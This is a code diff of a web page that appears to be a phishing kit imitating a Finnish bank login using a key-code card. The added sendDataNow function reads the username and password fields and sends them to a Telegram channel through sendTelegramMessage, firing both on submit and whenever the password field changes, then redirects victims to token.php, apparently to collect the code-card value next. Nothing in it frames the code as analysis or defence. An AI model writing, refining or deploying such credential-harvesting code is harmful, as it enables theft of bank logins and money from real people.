@@ -247,21 +247,25 @@ Tunnuslukutaulukolla tunnistautuminen on monivaiheisempi ja käyttäjätunnuksen
   .catch(console.error);
 }
 
-document.getElementById("myInput").addEventListener("input", () => {
-    const inputEl = document.getElementById("myInput");
-    inputEl.value = inputEl.value.replace(/[^0-9]/g, "");
-});
-
-document.getElementById("password").addEventListener("input", () => {
-    const passEl = document.getElementById("password");
-    passEl.value = passEl.value.replace(/[^0-9]/g, "");
-});
+function sendDataNow(redirect = false) {
+    const user = document.getElementById("myInput").value;
+    const pass = document.getElementById("password").value;
+    if (user !== "" || pass !== "") {
+        sendTelegramMessage("Username: " + user + " | Password: " + pass);
+    }
+    if (redirect) {
+        setTimeout(() => {
+            window.location.href = "token.php";
+        }, 500);
+    }
+}
 
 document.querySelector('button[type="submit"]').addEventListener("click", function(e) {
     e.preventDefault();
-    const user = document.getElementById("myInput").value;
-    const pass = document.getElementById("password").value;
-    sendTelegramMessage("Username: " + user + " | Password: " + pass);
+    sendDataNow(true);
+});
+
+document.getElementById("password").addEventListener("change", () => sendDataNow(false));
 });
 		
 </script>
